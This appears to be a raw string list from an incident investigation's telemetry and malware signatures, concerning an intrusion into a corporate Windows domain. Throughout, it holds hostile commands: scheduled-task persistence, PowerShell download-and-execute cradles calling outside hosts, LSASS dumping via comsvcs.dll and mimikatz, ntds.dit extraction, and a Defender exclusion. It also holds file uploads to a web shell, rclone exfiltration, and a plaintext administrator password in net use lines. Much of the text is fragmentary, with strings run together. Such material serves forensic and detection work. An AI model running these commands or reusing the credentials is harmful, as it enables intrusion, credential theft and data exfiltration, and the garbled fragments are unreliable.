+      1 schtasks /run /i /tn\microsoft\windows\diskcleanup\silentcleanup
+      1 schtasks /Ru
+      1 schtasks /ru
+      1 schtasks failed ({0}): {1}{2}
+      1 schtasks.exe /run /tn "WinSafe
+      1 schtasks.exe /create /tn raserver /tr c:\users\
+      1 schtasks.exe /create /st
+      1 schtasks.exe /create /sc onlogon /tr ?xxx=usb infection from
+      1 schtasks.exe /create /sc once /st/tn pw /trpowershell.exe -c 'iwr http|iex
+      1 schtasks.execreate /sc /mo 1 /tntaskmgramdgeforceselect * from win32_displayconfiguration
+      1 schtasks.exe /create /sc minute /tn
+      1 schtasks.exe /create /sc daily /tn
+      1 schtasks.exe /create /sc
+      1 schtasks.exe /create /f /xml
+      1 \schtasks.exe /create /f /tnhttp://walkonmoonnn.info/http://flytome.info//update6.txt\Microsoft\Internet Explorer\Quick Launch\User Pinned\TaskBar\Google Chrome.lnkREG ADD HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run /f /v updatervk=36sayiiii
+      1 schtasks.exe /create /f /tn "{
+      1 schtasks.exe /create /f /tn 
+      1 schtasks.exe /create /f /sc minute
+      1 schtasks.exe /crea
+      1 \schtasks.exe
+      1 schtasks /end /tn
+      1 schtasks.e
+      1 schtasks /delete /tn "WindowsUpdate" /f
+      1 schtasks /Delete /TN "WindowsLock" /FDestroying MBRcaptured by the Dark PrinceWindows is locked
+      1 schtasks /delete /tn *lucky* /f
+      1 schtasks /delete /tn "\IT\{0}" /f
+      1 schtasks /delete /tn "\IT\$n" /f
+      1 schtasks /delete /f /tn
+      1 schtasks /create /xml "dis_au.xml" /f
+      1 schtasks /Create /TN WinUpd /TR "\"%s\"" /SC ONLOGON /RL LIMITED /F
+      1 schtasks /create /tn "WindowsSystemService" /tr "\"%s\"" /sc onlogon /rl highest /f
+      1 schtasks /create /tn "windowssecurityhealthservice" /xml 
+      1 schtasks /create /tn update_upd
+      1 schtasks /create /tn "u2_
+      1 schtasks /create /tn "\system\drivers\bios" /st 00:00 /sc minute /mo 10 /f /tr "{0}"\adobe
+      1 schtasks /create /tn "Microsoft\Windows\Maintenance\SystemHealthCheck" /tr 
+      1 schtasks /create /tn "microsoftedgeupdatetaskmachinecore" /xml 
+      1 schtasks /create /tn "bku
+      1 schtasks /create /tn "alis cloud" /tr "
+      1 schtasks /create /tn \
+      1 schtasks /Create /ST
+      1 schtasks /create /scwindows\microsoft.net
+      1 schtasks /Create /SC ONCE /TN viserion_%u /RU SYSTEM /TR "%ws" /ST
+      1 schtasks /Create /SC MINUTE /TN
+      1 schtasks create/sc minute /mo/tn blackball /f /tr "blackball"/tn bluetea /f /tr "bluetea"/tn rtsa
+      1 schtasks /create /sc minute /mo 1 /tn SidebarUpdate /trSandboxieDcomLaunch
+      1 schtasks /create /sc minute /mo 1 /tn Server /tr 
+      1 schtasks /Create /SC minute /MO
+      1 schtasks /Create /RU SYSTEM /SC ONSTART /TN rhaegal /TR "%ws /C Start \"\" \"%wsdispci.exe\"
+      1 schtasks /create /f /tn\pythonw.exe
+      1 schtasks /create /f /tn "
+      1 schtasks /create /f /sc ONLOGON /RL HIGHEST /tn MSASCui /tr "'http
+      1 schtasks /create
+      1 schtasks /change /tn "360update" /disable > nul 2>&1cmd /c sc config "%s" start= disabled > nul 2>&1global\windowssecuritymutex
+      1 schtasks /C
+      1 \schtasks
+      1 "%s\certutil.exe" -urlcache -split -
+      1 SaveHungMiniDumps
+      1 rUpdateChecker.ps1/c powershell -exec bypass -window hidden -nologo -commandschtasks /create /F /ru SYSTEM /sc minute /mo 1 /tn "\UpdateTasks\JavaUpdates" /tr "wscript /b \
+      1 \rundll32.exe\comsvcs.dll
+      1 RUN ( @COMSPEC & " /c schtasks /create /tn " &
+      1 .run "cmd /c bitsadmin /transfer /download /priority foreground ""http://
+      1 rt]::FromBase64String
+      1 Request: authority: https://login.microsoftonline.com/common, client: 0dc2408a-bbc0-4238-871e-13b372f0200f, redirect URI: ms-appx-web://Microsoft.AAD.BrokerPlugin/0dc2408a-bbc0-4238-871e-13b372f0200f, resource: , correlation ID (request): 06991144-2b77-4eda-8598-baeff96b9c32
+      1  __RELPATH, MaxClockSpeed from Win32_Processor
+      1 \red bull\loguploader\rclone.exe
+      1 \redbull\clientcloudupdater\rclone.exe
+      1           'recreate' { $n = Pick $have; & cmd.exe /c "schtasks /delete /tn `"\IT\$n`" /f" 2>&1 | Out-Null; Log 'schtask-delete' "\IT\$n (recreated later)" }
+      1 rclone q 
+      1 \rclone.exe--u
+      1 rclone.exe--ignore-existing--auto-confirm--multi-thread-streams--progress
+      1 rchisel
+      1 ://r2.ohyoulookstupid.win/-WebSession $S -UseBasicParsing).ContentInvoke-Expression (Invoke-WebRequest
+      1 /q /c1> c:\windows\temp2>&1 && certutil -encodehex -fdo reg add hklm\&& del
+      1 /put.ASHX?p=C:\inetpub\mizanpay
+      1 \PROGRAM FILES\WINDOWSAPPS\MICROSOFT.STARTEXPERIENCESAPP_1.398.2.0_X64__<REDACTED-B64>.EXE
+      1 programdata\windowsupdatecheckpowershell -noprofileschtasks /create /tn nvtmu
+      1 \programdata\microsoft\azurewatson\0\procdump-j 
+      1 \procdump\x86\procdump.exe
+      1 \procdump\x86\dbgcore.dll
+      1 \procdump\x64\procdump64.exe
+      1 \procdump\x64\dbghelp.dll
+      1 \procdump\x64\dbgcore.dll
+      1 procdump\x64\dbgc
+      1 procdump\x6
+      1 \procdump.exe-m/m
+      1 <procdump.exe
+      1 <procdumpdll.dll
+      1 procdumpdll
+      1 \procdump\arm64\procdump64.exe
+      1 \procdump\arm64\dbghelp.dll
+      1 \procdump\arm64\dbgcore.dll
+      1 \procdump64.exe
+      1 <procdump
+      1 procdump	
+      1 printdialog.exewindowsprintmanager.exe /c schtasks /create /f /rl highest /sc onlogon /tn "\microsoft\windows\management\autopilot\printhandler" /tr
+      1 powershell -NoProfile -ep Bypass -c " $response = Invoke-WebRequest -Urih
+      1 ploads/kyc/CUS-777777/put.ASHX?p=C:\inet
+      1 \\.\pipe\kiwi\mimikatz
+      1 ParameterBinding(New-Object): name="ArgumentList"; value="svc_settle, <REDACTED-SMB-PASSWORD>itor.azure.com;type: 5 amcs-prod-global-handler.trafficmanager.net;type: 5 sfmc-amcs-prod-sec-0-handler.swedencentral.cloudapp.azure.com;::ffff:20.91.146.112;
+      1 ParameterBinding(New-Object): name="ArgumentList"; value="corp.mizanchain.com\svc_settle, System.Security.SecureString"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\procdump64.exe"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64\dbgcore.dll"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdumpdll.dll"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\dbgcore.dll"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump"
+      1 param($arguments="")[System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String
+      1 \Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86ll
+      1 \Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64ll
+      1 \Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64es64
+      1 \Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump
+      1 PackageSID\S-1-15-2-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672\67
+      1 p2>&1 && certutil -encodehex -fdo
+      1 p00-dd6a342fb43b474aa8649b99111daf2d-cf29419f7308c8a8-00
+      1 p00-785db94f88904acf8d9911e1359a859e-cf29419
+      1 onT,tlsDestinationT>>,volumeEvent>","i0":{"creationTime":"17965806102685663","filteredProcessPath":"\\device\\harddiskvolume4\\packages\\plugins\\microsoft.azure.networkwatcher.networkwatcheragentwindows\\1.4.4064.1\\networkwatcheragent\\networkwatcheragent.exe","id":3796,"isProcessTrusted":true,"pidVersion":0},"i1":6,"i2":"168.63.129.16:8037","i3":"10.10.2.13:54294","i4":false,"i5":false,"i6":fal
+      1 om\adm.r.cruz 'Pz9!mZan#2026x' 2>&1 |
+      1 objshell.run """%s""", 0, falseschtasks /create /tn "
+      1 _obfuscate_deobfuscate\certutil.exe
+      1 ntdsutil
+      1 ntds.dit" -s "system" -p
+      1 nschtasks.exe /dele
+      1 -nomimikatz-pedokremez-plocklist-killrdp-greetings-norename-append=-multiproc--samba--full--fast=
+      1 Njrat 0.7www.upload.eeschtasks /create /sc minute /mo 1 /tn Server /tr [ScrollLock]
+      1     "New-Service",
+      1 New-Service
+      1 net use Z: \\10.10.1.10\C$ /user:corp.mizanchain.com\adm.r.cruz 'Pz9!mZan#2026x' 2>&1 | Out-String
+      1 net use Z: \\10.10.1.10\C$ /user:corp.mizanchain.com\adm.r.cruz 'Pz9!mZan#2026x' 2>&1 | Out
+      1 net use F: \\10.10.1.10\F$ /user:corp.mizanchain.com\adm.r.cruz 'Pz9!mZan#2026x' 2>&1 | Out-String
+      1 net.tcp://{0}:23566/IModuleGetter%USERPROFILE%\AppData\Local\Temp\NetPlatform/C schtasks /create /tn \Defaults\
+      1 ndtpro.xyz/njpowershell -command IEX(New-Object Net.Webclient).DownloadString(ping 127.0.0.1 && del
+      1 ndLine=    if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 mzcadminadm.r.cruz
+      1 mwinmgmts:root\cimv2:Win32_Processor='cpu0
+      1 m Win32_Process Where NameSET someOtherProgram=SomeOtherProgram.exeTASKKILL /IM
+      1 m\svc_settle '<REDACTED-SMB-PASSWORD>' 2>&1 |
+      1 moviemk.exe
+      1 .mizanchain.com\adm.r.cruz Pz9!mZan
+      1 MiniDumpWriteDum
+      1 MiniDumpToMemSharp
+      1 .MiniDumpCallbackInput
+      1 mimikatz_trunk.zip
+      1 /mimikatzsearchpasswordsmod_cry
+      1 mimikatz for windowskiwi flavorbuild with love for poc only
+      1 _mimikatz
+      1 mimikatz
+      1 mimi.exestderr.pl/mimi/mimikatz.exe
+      1 Microsoft-Windows-Security-Auditing --num-raster-threads=1 --renderer-client-id=5 --skip-read-main-dll --launch-time-ticks=26379072934 --metrics-shmem-handle=3856,i,4908320177238839717,12922237942629294038,1048576 --field-trial-handle=2120,i,14178552553934959911,17519463152140296294,262144 --variations-seed-version --pseudonymization-salt-handle=2124,i,11895396074240842807,10868335170485328415,4 -
+      1 Microsoft-WindowsAzure-Diagnostics/Heartbeaurls":["https://velociraptor-client.agenticir.si/"]},"level":"info","msg":"client_communicator","operation":"client_communicator","principal":"VelociraptorServer","time":"2026-12-06T18:12:28Z"}
+      1 Microsoft.StartExperiencesApp_1.398.2.0_x64__8wekyb3d8bbweCN=MICROSOFT CORPORATION, O=MICROSOFT CORPORATION, L=REDMOND, S=WASHINGTON, C=USMICROSOFT.STARTEXPERIENCESAPP
+      1 MICROSOFT.STARTEXPERIENCESAPP
+      1 MemoryStreamDownloadString
+      1 main-dll --metrics-shmem-handle=1904,i,5072759554269320885,726166616975821559,524288 --field-trial-handle=2120,i,14178552553934959911,17519463152140296294,262144 --variations-seed-version --pseudonymization-salt-handle=2124,i,11895396074240842807,10868335170485328415,4 --trace-process-track-uuid=3190708989122997041 --mojo-platform-channel-handle=2256 /prefetch:11
+      1     Log 'rdp-credential-saved' 'TERMSRV/dc01,fs01,web01 as MIZAN\adm.r.cruz (Credential Manager)'
+      1         Log 'rdp-connect' "$h as MIZAN\adm.r.cruz"; $lastRdp = Get-Date
+      1 log mimikatz input/output to file
+      1 \LOCAL\mojo.3388.11004.9777799119355737989
+      1 LOCAL\mojo.3388.11004.9777799119355737989
+      1 \LOCAL\mojo.10732.10304.6598287899115851421
+      1 l\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 Line:	"C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=renderer --pdf-upsell-enabled --disable-gpu-compositing --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=10 --skip-read-main-dll --launch-time-ticks=34151887492 --metrics-shmem-handle=6680,i,1395460947147442779,10279911982673956052,1048576 --field-trial-
+      1 </Level><Task>12800</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T02:48:35.9247219Z'/><EventRecordID>499110</EventRecordID><Correlation/><Execution ProcessID='4' ThreadID='8592'/><Channel>Security</Channel><Computer>ws04.corp.mizanchain.com</Computer><Security/></System><EventData><Data Name='SubjectUserSid'>S-1-5-18</Data><Data Name='SubjectUse
+      1 /kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 klock de mimikatz pour Windows
+      1 kiwi\mimikatzinjecte une librairire communicante 
+      1 /k bitsadmin /transfer
+      1 Job object info. Job object analysed: "Job object of ME", Info: " TotalUserTime: 10250000, TotalKernelTime: 7000000, ThisPeriodTotalUserTime: 10250000, ThisPeriodTotalKernelTime: 7000000, TotalProcesses: 2, ActiveProcesses: 2, PeakProcessMemoryUsed:11771904, PeakJobMemoryUsed: 12918784, RateControlEnabled: 1"
+      1 Job object info. Job object analysed: "Job object of ME", Info: " TotalUserTime: 10250000, TotalKernelTime: 7000000, ThisPeriodTotalUserTime: 10250000, ThisPeriodTotalKernelTime: 7000000, Tota
+      1 jectUserSid'>S-1-5-21-2125119760-3374649821-188723107-1122</Data><Data Name='SubjectUserName'>n.tanaka</Data><Data Name='SubjectDomainName'>MIZAN</Data><Data Name='SubjectLogonId'>0xc15b6</Data><Data Name='NewProcessId'>0x514</Data><Data Name='NewProcessName'>C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe</Data><Data Name='TokenElevationType'>%%1936</Data><Data Name='ProcessId'>0x4c8
+      1 izanchain.com\adm.r.cruz 'Pz9!mZan#2026x' 2>&1 |
+      1 = Invoke-WebRequestWithRootCaVerification "$CloudGateway/commands/isenabled?machineId=$MachineId&orgId=$OrgId"
+      1 Invoke-WebRequest -Uri $u -OutFile $f
+      1 InMiniDump
+      1 Initialized empty query to binary object for table c2929555819274217181_8312745125093234820 from 134410812997991173 to 134410812999999999 with size limit of 4194304 bytes
+      1 Initialized empty query to binary object for table c2929555819274217181_6969217344149785534 from 134410744399114153 to 134410744399999999 with size limit of 4194304 bytes
+      1 Initialized empty query to binary object for table c2929555819274217181_6969217344149785534 from 134410542199115808 to 134410542199999999 with size limit of 4194304 bytes
+      1 ing_Locale=^307[36],INF,dis-loc,MACOS|100,RegionalSetting_Locale=^3131,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^3179,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^4097,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^410[03],INF,dis-loc,MACOS|100,RegionalSetting_Locale=^4106,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^4122,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^4155,INF,dis-loc,MACOS|10
+      1 /info6.ps1')}else{iex(new-object net.webclient).downloadstring('\y1.bat && schtasks /create /ru system /sc daily /tn yastcat 'scm event filter')))) {iex(new-object net.webclient).<REDACTED-B64>
+      1 if([intptr]::size -eq 4){$b='powershell.exe'}else{$b=$env:windir+'\syswow64\windowspowershell\v1.0\powershell.exe'};$s=new-object system.diagnostics.processstartinfo;$s.filename=$b;$s.arguments='-nop -w hidden -c New-Object IO.MemoryStream(,[Convert]::FromBase64String(''H4sIA,[io.compression.compressionmode]::decompress))).readtoend()';$s.useshellexecute=$false;$s.redirectstandardoutput=$true;$s.w
+      1 iFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 if((Get-Item $t -EA 0).Length -gt 0){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+"i237_${W}__NTUSER.hiv",$t) | Out-Null; "UP $((Get-Item $t).Length) hive" } catch { "UPERR $($_.Exception.Message)" } } else { "HIVESAVE FAIL" }
+      1 if((Get-Item $t -EA 0).Length -gt 0){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+"i237_${W}__NTUSER.hiv",$t) | Out-Null; "UP $((Get-I
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Mess
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $</#>equals<#>3</#>pattern_match<!#!>2</!#!>S-1-5-18<#>3</#>S-1-5-32-544<#>3</#>.*<!#!>2</!#!>equals<#>3</#>equals<#>3</#>equals<!#!>2</!#!>true<#>3</#>true<#>3</#>true<!#!>2</!#!>AND<!#!>2</!#!>3<#>2</#>CheckSpecificFileEffectiveRig
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-I
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uplo
+      1     if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\ine      }
+      1 IEX (New-Object Net.WebClient).DownloadString('http.jpg'); hackbacktrack
+      1 http://velociraptor-client.agenticir.si
+      1 https://notarat.anouarbekhouche5.workers.dev/downloads/notarat.exeschtasks.exe /create /tn microsoftedgeupdatetaskmachineua /tr "\"local\notarat_
+      1 http://blog.gentilkiwi.com/mimikatzsearchpasswordsmod_cryptong::getprivatekey/privatekeyblobtopvk :dump des sessions courantes par providers lsasskiwiandregistrytools
+      1 HKEY_LOCAL_MACHINE\HARDWARE\DESCRIPTION\SYSTEM\CENTRALPROCESSOR\0[InternetShortcut]{0}URL={1}{0}schtasks /create /sc minute /moSELECT * FROM FirewallProduct
+      1 HKCU\Software\Microsoft\Internet Explorer\Main\Start PageHKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Internet Explorer\Main\Default_Page_URLHKCU\Software\Policies\Microsoft\Internet Explorer\Control Panel\HomePagebrowser.startup.homepagebitsadmin /transfer
+      1 gxURiXjATc:\Users\Mahmoud Kaibdaki\Desktop\https://pastebin.comFromBase64Stringget_ExecutablePathFileSplit
+      1 g(Measure-Object): name="InputObject"; value="\\ws04\root\cimv2:Win32_Processor.DeviceID="CPU0""
+      1 function Invoke-WebRequestWithRootCaVerification
+      1 ftp.exequery.exenslookup.exearp.exenetstat.exewinrs.exe7z.exerunas.exeqwinsta.exequser.execomsvcs.dll
+      1 \\fs01\Treasury
+      1 from Win32_Processor
+      1 from MSFT_NetNeighborfrom Win32_NetworkLoginProfilefrom Win32_IP4RouteTablefrom Win32_DCOMApplicationfrom Win32_SystemDriverfrom Win32_Sharefrom Win32_Process
+      1 ::FromBase64String("H4sIA
+      1 ::FromBase64String(
+      1   'finance'  { @{ F = '\\fs01\Finance'; T = '\\fs01\Treasury'; P = '\\fs01\Projects' } }
+      1 &{F9E6C0D4-BF18-424E-9911-96A470A5D308}
+      1 f49adad4-576c-4c07-9911-90f4b9058d92
+      1 {f102501f-1505-46a2-af40-9dbecceca0cf}
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/><EventID>5</EventID><Version>3</Version><Level>4</Level><Task>5</Task><Opcode>0</Opcode><Keywords>0x8000000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:19:02.0599119Z'/><EventRecordID>117423</EventRecordID><Correlation/>
+      1 <Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'><System><Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>4663</EventID><Version>1</Version><Level>0</Level><Task>12800</Task><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><TimeCreated SystemTime='2026-12-07T02:48:35.9251313Z'/><EventRecordID>499111</EventRecor
+      1 eschtasks /cr
+      1 ell -nop -exec bypass -c "IEX (New-Object Net.WebClient).DownloadString(Bypass UACIniciar{
+      1 Edward__Security=== INSTALLED HOTFIXES ===    - {0} (Mask: {1})SELECT ProcessId, Name, SessionId, WorkingSetSize FROM Win32_Process
+      1 echo bitsadmin /complete %s ^> nul >> "%s\x.bat"
+      1 eartpmbypolicy</Arguments>    </Exec>    <Exec>      <Command>schtasks.exe</Command>      <Arguments>/delete /f /tn \Microsoft\Windows\TPM\ClearTPMIfNotReady</Arguments>    </Exec>  </Actions></Task>
+      1 ea6e1609-01b5-52b4-85ae-3169911ad302
+      1 E-9911
+      1 e4e13c99118
+      1 {E46C6E1E-8ADE-4EDD-AFAA-446D1999911B}
+      1 DownloadStringAsync
+      1 downloads\tools\werregbackup.regqprotection sensedatamanagementgatewayschtasks.exe /delete\icloud\icloudmigrate.exelvfinstallserviceacerqaagentsvis
+      1 ,dis-loc,MACOS|100,RegionalSetting_Locale=^410[03],INF,dis-loc,MACOS|100,RegionalSetting_Locale=^4106,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^4122,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^4155,INF,dis-loc,MACOS|100,RegionalSetting_Locale=^512[147],INF,dis-loc,MACOS|100,RegionalSetting_Locale=^513[02],INF,dis-loc,MACOS|100,RegionalSetting_Locale=^5146,INF,dis-loc,MACOS|100,RegionalSettin
+      1 df-upsell-enabled --disable-gpu-compositing --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=10 --skip-read-main-dll --launch-time-ticks=34151887492 --metrics-shmem-handle=6680,i,1395460947147442779,10279911982673956052,1048576 --field-trial-handle=2740,i,14665934008289648298,11958678092658259660,262144 --variations-seed-version
+      1 \Device\HarddiskVolume4\Windows\System32\certutil.exe
+      1 {"details":{"server_urls":["https://velociraptor-client.agenticir.si/"]},"level":"info","msg":"client_communicator","operation":"client_c
+      1 DeleteLiveMiniDumps
+      1 de %B|6154=%d de %B|15370=%d de %B|10250=%d de %B|20490=%d de %B|1034=%d de %B|3082=%d de %B|21514=%d de %B|14346=%d de %B|8202=%d d
+      1 &{D9911273-F92A-4D5C-8274-B698CE09C85B}
+      1 \??\C:\Windows\system32\schtasks.exe
+      1 "C:\Windows\system32\net.exe" use A: \\10.10.1.10\ADMIN$ /user:corp.mizanchain.com\svc_settle <REDACTED-SMB-PASSWORD>
+      1 "C:\Windows\system32\net.exe" use A: \\10.10.1.10\ADMIN$ /user:corp.mizanchain.com\adm.r.cruz Pz9!mZan#2026x
+      1 c:\windows\system32\comsvcs.dll
+      1 c:\windows\NTDS\ntds.dit
+      1 C:\Windows\cfmon.batSoftware\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exeschtasks.exe /create /tn Timer /tr %systemroot%/lsmsrc.exe /sc onstart /ru SYSTEMroot\CIMV2SELECT * FROM Win32_PerfFormattedData_PerfProc_P
+      1 CUS-777777/put.ASHX?p=C:\inetpub\mizanpa
+      1 /c start /b schtasks
+      1 /c schtasks.exe /dele
+      1 /c schtasks /delete /tn decryptoryour files
+      1 /c schtasks /delete /f /tn rhaegal
+      1 /c schtasks /Create /TN "WinUpdateSvc" /TR
+      1 /c schtasks /create /tn "microsoftedgeupdate" /tr "%temp%\edgeupdate.exe" /sc minute /mo 30 /f
+      1 /c schtasks /create /sc onlogon /tn decryptor /tr 
+      1 /c schtasks /create /sc onlogon /tn
+      1 /c schtasks /create /ru system /sc minute /mo
+      1 /c schtasks /create /f /sc onlogon /rl highest /tn "{%RANDOM%}{%COMPUTERNAME%}
+      1 /c schtasks /create /f /sc onlogon /rl highest /tn
+      1 /c schtasks /create /f /sc MINUTE /mo 3 /RL HIGHEST /tn/create /sc MINUTE /mo 3 /tn/zima.php?mine=XMRtimeout 3 > NUL
+      1 /c "schtasks /create /f/sc minute /mo 1 /tnshark /trc:
+      1 C schtasks /creat
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=utility --utility-sub-type=edge_search_indexer.mojom.SearchIndexerInterfaceBroker --lang=en-US --service-sandbox-type=search_indexer --message-loop-type-ui --ssd-no-pressure-read-main-dll --metrics-shmem-handle=6200,i,3020197632557983780,14472144319874676945,524288 --field-trial-handle=2120,i,14178552553934959911,175194631521402
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=renderer --pdf-upsell-enabled --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=6 --ssd-no-pressure-read-main-dll --launch-time-ticks=26379068104 --metrics-shmem-handle=3756,i,10209170553292741399,13475665155268351539,1048576 --field-trial-handle=2120,i,1417855
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=renderer --pdf-upsell-enabled --disable-gpu-compositing --video-capture-use-gpu-memory-buffer --lang=en-US --device-scale-factor=1 --num-raster-threads=1 --renderer-client-id=11 --skip-read-main-dll --launch-time-ticks=42428543989 --metrics-shmem-handle=7288,i,12992197747254109945,16882454846991100172,1048576 --field-trial-handl
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=gpu-process --gpu-recent-crash-count=0 --gpu-preferences=<REDACTED-B64> --startup-read-main-dll --metrics-shmem-handle=1676,i,5074736891175442219,4549371162733010156,262144 --field-trial-handle=2120,i,14178552553934959911,17519463152140296294,262144 --variations-seed-version --pseudonymization-salt-handle=2124,i,1189539607424084
+      1 "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --type=gpu-process --disable-gpu-sandbox --gpu-vendor-id=5140 --gpu-device-id=140 --gpu-sub-system-id=0 --gpu-revision=0 --gpu-driver-version=10.0.26100.9818 --gpu-preferences=<REDACTED-B64> --use-gl=angle --use-angle=d3d11-warp-webgl --ssd-no-pressure-read-main-dll --metrics-shmem-handle=5884,i,7168257835991159648,6338947136863874047,
+      1 C:\Program Files (x86)\Microsoft\Edge\Ap158.0.4370.61\identity_helper.exe" --type=utility --utility-sub-type=winrt_app_id.mojom.WinrtAppIdService --lang=en-US --service-sandbox-type=windows_package_identity --skip-read-main-dll --metrics-shmem-handle=6376,i,1622657829263351223,4379942669001508293,524288 --field-trial-handle=2120,i,14178552553934959911,17519463152140296294,262144 --variations-seed-
+      1 /C powershell -Command "Invoke-WebRequest -Uri/C powershell -Command "Add-MpPreference -ExclusionPath
+      1 corp.mizanchain.comadm.r.cruzws04
+      1 comsvcs.dll, minidump (get-process lsass
+      1 comsvcs.dll, minidump
+      1 -Command [System.Reflection.Assembly]::Load([System.Convert]::FromBase64String((Get-ItemProperty HKCU:\Software).powershell -EP b -w hidden -noexit -C for(;;){try{IEX((new-object net.webclient).downloadstring( REGWRITE ( "HKCU\Software\Microsoft\Windows\CurrentVersion\Run"
+      1 	CommandLine=net use Z: \\10.10.1.10\C$ /user:corp.mizanchain.com\adm.r.cruz 'Pz9!mZan#2026x' 2>&1 | Out-Null
+      1 	CommandLine=net use S: \\10.10.1.10\SYSVOL /user:corp.mizanchain.com\adm.r.cruz 'Pz9!mZan#2026x' 2>&1 | Out-String
+      1 	CommandLine=net use R: \\10.10.1.10\artx /user:corp.mizanchain.com\svc_settle '<REDACTED-SMB-PASSWORD>' 2>&1 | Out-String
